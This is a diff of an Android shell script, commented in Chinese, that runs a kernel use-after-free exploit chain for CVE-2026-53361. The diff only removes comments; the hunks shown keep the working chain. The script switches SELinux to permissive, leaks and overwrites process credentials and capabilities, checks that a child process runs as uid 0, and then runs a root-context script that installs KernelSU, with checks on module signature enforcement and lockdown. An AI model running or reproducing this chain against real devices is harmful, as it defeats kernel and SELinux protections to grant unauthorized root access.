@@ -1,5 +1,4 @@
 #!/system/bin/sh
-# 9.458: CVE-2026-53361 可行性链（不含 KernelSU）。
 #   safegate(selinux permissive) -> credleak -> 配对写 cap -> credchild 自证 uid=0
 # 退出码 0 且最后一行 EK53361_RESULT=OK 才算成功。任何阶段失败都留证据再退出。
 D=${EK53361_DIR:-/data/local/tmp/ek53361}
@@ -7,7 +6,6 @@ E=$D/EK-53361
 P=$D/EK-53361.profile
 PROG=/data/local/tmp/uaf_progress
 CHILD=/data/local/tmp/credchild
-# 9.731: 单实例锁 —— 两路同时打同一条 UAF 链会互踩 uaf_progress / credchild_* 这些全局固定名。
 #   2026-12-17 真机正是在「App 点一次 + 手工再跑一次」之后掉线的形态，先互斥再谈成功率。
 #   锁放 $D 之外（App 每轮 rm -rf $D 会把锁一起删掉），holder pid 已死（含重启残留）才就地接管。
 # ---- 9.692（审计 FINAL §5 / a53361-P0-1）：permissive 是整机状态，本脚本自己写不回去 ----
@@ -58,7 +56,6 @@ fi
 rm -f /data/local/tmp/credinfo "$CHILD"_* /data/local/tmp/credchild_go_*
 : > "$PROG"
 
-# 9.459: 管理器包名由 App 通过 EK53361_MGR 传入；post.sh 是 uid0 下跑的装 ksud 脚本，
 # 53361 引擎只从 env 读 EK53361_POST 再经 argv 传给 credchild -> execprobe -> sh post.sh。
 MGR=${EK53361_MGR:-}
 if [ -z "$MGR" ]; then echo "EK53361_RESULT=R9 ok=0 why=no_manager"; exit 9; fi
@@ -75,7 +72,6 @@ SNM=$(printf '%s\n' "$PC" | grep -c '^slab_nomerge')
 PS=$(getconf PAGE_SIZE 2>/dev/null)
 [ -n "$PS" ] || PS=$(grep -i '^pagesize' /proc/cpuinfo 2>/dev/null | head -n 1 | tr -dc '0-9')
 echo "EK53361_PRECHECK modules_disabled=$MD lockdown=$LK init_on_alloc=$IOA init_on_free=$IOF slab_nomerge=$SNM pagesize=$PS"
-# 9.508: 把模块签名策略提前摊开（这里只读，不改；改在 post.sh 的 uid0 上下文里做）。
 #   sig_enforce=1 且参数 0444 -> force：uid0 仍会拿到，但模块这关必拒，不再白跑 late-load。
 #   sig_enforce=1 且参数 0644 -> toggleable：post.sh 会先关掉再 finit。
 SE=$(cat /sys/module/module/parameters/sig_enforce 2>/dev/null)
@@ -112,7 +108,6 @@ esac
 if [ -n "$PS" ] && [ "$PS" != "4096" ]; then
   echo "EK53361_PRECHECK_WARN=pagesize_$PS（profile 按 4k 标定，命中率会下降）"
 fi
-# 9.478: 与上游 harness/ksu_chain.sh 一致 —— 两个 cred 偏移从 profile 读，读不到才用默认 0x44/0x34
 CRED_PERM_OFF=$(sed -n 's/^cred_fsuid_off=//p' "$P" 2>/dev/null)
 CRED_BSET_OFF=$(sed -n 's/^cred_caps_off=//p' "$P" 2>/dev/null)
 [ -n "$CRED_PERM_OFF" ] || CRED_PERM_OFF=0x34
@@ -155,7 +150,6 @@ if [ -f "$D/post.sh" ]; then
   TS0=$(date +%s 2>/dev/null)
   echo "EK53361_POST=$EK53361_POST"
 fi
-# 9.692（审计 a53361-P0-2）：原来只判「post.log 里有 EK53361_POST_START ts=」这个前缀是否存在，
 #   不与本轮 TS0 比较。上一轮遗留的 post.log（uid0 写的 0600，某些机型上 App 的 rm 清不掉）
 #   带着同一行前缀 ⇒ 新一轮会把旧结论当本轮结论（R13 误报、甚至把旧 OK 当成功）。
 #   这里取最后一条 POST_START 的 ts，必须 >= 本轮 TS0 才算本轮的身份证；拿不到 TS0 时退回旧行为。
@@ -169,7 +163,6 @@ post_is_this_run() {
 }
 ENF=$(cat /sys/fs/selinux/enforce 2>/dev/null)
 ENF0=$ENF; echo "EK53361_ENF0=$ENF"
-# 9.488：删掉 9.467 那个「每 boot 只能跑一轮」的守卫。它从来没有生效过 ——
 # 当时只写了「文件存在就退出」的判断，全树没有任何地方创建那个标记文件。
 # 而且真机实测同一 boot 连跑四轮、第四轮全绿，说明「第二轮必挂」不成立。
 # 53361 内核侧没有 99491 那种 fire_guard/PARKED 名额，同一 boot 可以反复跑；
@@ -178,7 +171,6 @@ BOOTID=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null | tr -d " \n")
 [ -n "$BOOTID" ] || BOOTID=$(cat /proc/sys/kernel/random/uuid 2>/dev/null | tr -d " \n")
 echo "EK53361_BOOT=$BOOTID"
 echo "EK53361_RERUN_NOTE=same-boot rerun allowed; reboot only if the last run died at anchor/uhid"
-# 9.519（用户 m20195）：safegate 加硬超时 + 进度行。原版把整段输出重定向进文件，
 #   300 轮里每轮都可能白等，界面一行都没有，用户只看到「一直卡这」。现在每 10 s 打一行
 #   已耗时/日志字节数，180 s 未结束就杀掉并摊开 tail；TRACEFS 读不到时先明说。
 TR_RAW=/sys/kernel/tracing/trace_pipe_raw
@@ -229,7 +221,6 @@ fi
 if [ "$ENF0" != "0" ] && [ "$ENF" = "0" ]; then ENF_TOUCHED=1; fi
 
 echo "EK53361_STAGE=credleak"
-# 9.495: 这里原有一行 date > "$MARK"（9.467 的「每 boot 一次」守卫）。9.488 删守卫后 $MARK 已空，
 #   每轮只会在日志里刷两条 "can't create : No such file or directory"，删掉。
 "$E" --profile "$P" chain2 --attempts 1 --gate 0 --wtarg credleak >"$D/credleak.log" 2>&1
 echo "EK53361_CREDLEAK_RC=$?"
@@ -308,7 +299,6 @@ fi
 
 echo "EK53361_STAGE=proof"
 R5WHY=marker_unseen
-# 9.531: go marker 原来用 ": >" 写 0 B 空文件。credchild 侧用 Path::exists() 判定，
 #   但 0 B 文件在部分 SELinux/文件系统状态下 stat 会失败（exists 静默 false），
 #   子进程就会白等 1 小时。上游 ksu_chain.sh:145 写的是 "1"，这里对齐并回读大小。
 printf '1\n' > "/data/local/tmp/credchild_go_$TOKEN" 2>/dev/null
@@ -319,13 +309,11 @@ while [ "$i" -lt 1200 ]; do
   [ -s "$CHILD"_"$TOKEN".txt ] && break
   sleep 0.1
   i=$((i+1))
-  # 9.531: 每 50 tick（约 7 s）打一次心跳，能看出子进程还在不在，
   #   而不是等 120 s 后才知道没结果。
   if [ $((i % 50)) -eq 0 ]; then
     if [ -n "$CPID" ] && [ -d "/proc/$CPID" ]; then AL=1; else AL=0; fi
     echo "EK53361_PROOF_TICK=$i alive=$AL"
   fi
-  # 9.531: 子进程只在启动时 stat 一次 marker（上游是轮询，本链是单次 wait 循环）。
   #   若第一次写入与它的 stat 撞在同一个 inode 未落盘的窗口里，它就会白等到 1 小时。
   #   这里每 20 tick（约 2 s）重写一次，把「一次性握手」变成「持续握手」。
   if [ $((i % 20)) -eq 0 ]; then
@@ -334,12 +322,10 @@ while [ "$i" -lt 1200 ]; do
 done
 echo "EK53361_PROOF_WAIT_TICKS=$i"
 tail -n 6 "$D/capwrite.log" 2>/dev/null
-# 9.531: 等不到 report 时，原来只有 capwrite 的尾巴，看不出子进程是"没看见 marker"
 #   还是"看见了但死了"。这里补齐 credleak 后段 + /proc 存活 + 落地文件三组证据。
 if [ ! -s "$CHILD"_"$TOKEN".txt ]; then
   echo "-- credleak tail --"
   tail -n 24 "$D/credleak.log" 2>/dev/null
-  # 9.531: 子进程的 println 直接落在 credleak.log（fd1 继承）。
   #   全量 grep 一遍，比 tail 24 行可靠——引擎在 credleak 后段还会刷很多行。
   echo "EK53361_CHILD_SAID=$(grep -c 'credchild-proof' "$D/credleak.log" 2>/dev/null)"
   grep 'credchild\|credleak' "$D/credleak.log" 2>/dev/null | tail -n 12
@@ -349,7 +335,6 @@ if [ ! -s "$CHILD"_"$TOKEN".txt ]; then
     echo "EK53361_CHILD_ALIVE=1"
     grep -E '^(Name|State|Tgid|Uid|Gid|CapEff|CapPrm|CapBnd|SigQ|Seccomp):' "/proc/$CPID/status" 2>/dev/null
     echo "EK53361_CHILD_CMDLINE=$(tr '\0' ' ' < "/proc/$CPID/cmdline" 2>/dev/null)"
-    # 9.531: 子进程的 SELinux 域决定它能不能 stat/写 /data/local/tmp；
     #   域不对时 exists() 静默 false，就会白等 1 小时。
     echo "EK53361_CHILD_SID=$(cat "/proc/$CPID/attr/current" 2>/dev/null)"
     echo "EK53361_SELF_SID=$(cat /proc/self/attr/current 2>/dev/null)"
@@ -360,14 +345,12 @@ if [ ! -s "$CHILD"_"$TOKEN".txt ]; then
   echo "-- credchild files --"
   ls -l /data/local/tmp/credchild* 2>/dev/null
   ls -ldZ /data/local/tmp 2>/dev/null
-  # 9.531: 子进程被内核干掉（OOM/avc/信号）时 /proc 里什么都不剩，
   #   只能靠内核环与 crash buffer 说话。dmesg 受限就自动跳过。
   echo "-- kernel log --"
   dmesg 2>/dev/null | grep -iE 'credchild|avc: *denied|out of memory|oom-kill|segfault' | tail -n 12
   echo "-- crash buffer --"
   logcat -d -b crash -t 30 2>/dev/null | tail -n 20
   echo "EK53361_CREDINFO=$(cat /data/local/tmp/credinfo 2>/dev/null)"
-  # 9.531: 把 R5 拆成三种可区分的失败，别都报 no_child_report
   #   child_gone   = 子进程已不在（被 OOM/SELinux/信号杀掉），它根本没机会写 report
   #   child_stuck  = 子进程还活着但没出 report（卡在 capset/mount，或没看见 go marker）
   if [ -n "$CPID" ] && [ -d "/proc/$CPID" ]; then
@@ -411,7 +394,6 @@ echo "EK53361_STAGE=ksud"
     k=0
     stall=0
     last=-1
-    # 9.479: 不再盲等 180 s。三种退出：post.sh 落了 ksu.done、post.log 已出现终局行、
     #        或者 post.log 连续 30 s 没有新字节（说明它卡住或已死）。
     while [ "$k" -lt 1800 ]; do
       [ -f "$D/ksu.done" ] && break
@@ -438,7 +420,6 @@ echo "EK53361_STAGE=ksud"
       sleep 0.1
       k=$((k+1))
     done
-    # 9.461: 无论成没成，都把证据摊开 —— 上一版（9.459）日志到这里就断了，
     # 分不清是 post.sh 没执行、还是执行了但 ksud 起不来。
     echo "EK53361_KSU_WAIT_TICKS=$k"
     EP="/data/local/tmp/execprobe_$TOKEN.txt"
@@ -486,7 +467,6 @@ echo "EK53361_STAGE=ksud"
     KRES=$(grep -h 'EK53361_KSU_RESULT=' "$PL" 2>/dev/null | tail -n 1)
     echo "EK53361_KSU_VERDICT=$KRES"
     # ---- 9.678：管理器认领不再是字面量 ----
-    #   9.677 之前这里把管理器态写成字面量 unverified，全链从未看过内核到底认没认 —— 而 9.677 真机
     #   恰恰是 su 可用、管理器 UI 显示未安装。现在只认 post.sh 落盘的 dmesg 证据
     #   （EK53361_MGR_STATE=，最后一次为准）：
     #     crowned   → 内核打出本 pkg 的 "Crowning manager: <pkg>(uid=<uid>)"，registered
@@ -513,7 +493,6 @@ echo "EK53361_STAGE=ksud"
     case "$KRES" in
       *"=OK"*) echo "EK53361_RESULT=OK ok=1 uid=0 ksud=1 root=1 $MGRX what=root_caps+ksu"; echo "[+] ksu ready"; exit 0 ;;
     esac
-    # 9.508: post.sh 的装载前置判定已经把原因写进 KSU_RESULT=... why=xxx；原样翻成 R7，
     #   让 App 显示具体是“签名强制/ lockdown”而不是笼统的 ksud_not_loaded。
     KWHY=$(printf '%s' "$KRES" | sed -n 's/.*why=\([a-z0-9_]*\).*/\1/p')
     case "$KWHY" in
@@ -548,7 +527,6 @@ echo "EK53361_STAGE=ksud"
         echo "[!] uid=0 已经拿到（credchild 自证），只是 KSU 模块装不上：重签 ko / 刷内置 KSU 内核 / 只用 uid0。"
         exit 7 ;;
     esac
-    # 9.533：模块名按 profile 的 ksu_module_name（缺省 kernelsu），不再写死
     KON=$(sed -n 's/^ksu_module_name=//p' "$P" 2>/dev/null | head -n 1)
     [ -n "$KON" ] || KON=kernelsu
     case "$KON" in *.ko) KON=${KON%.ko} ;; esac
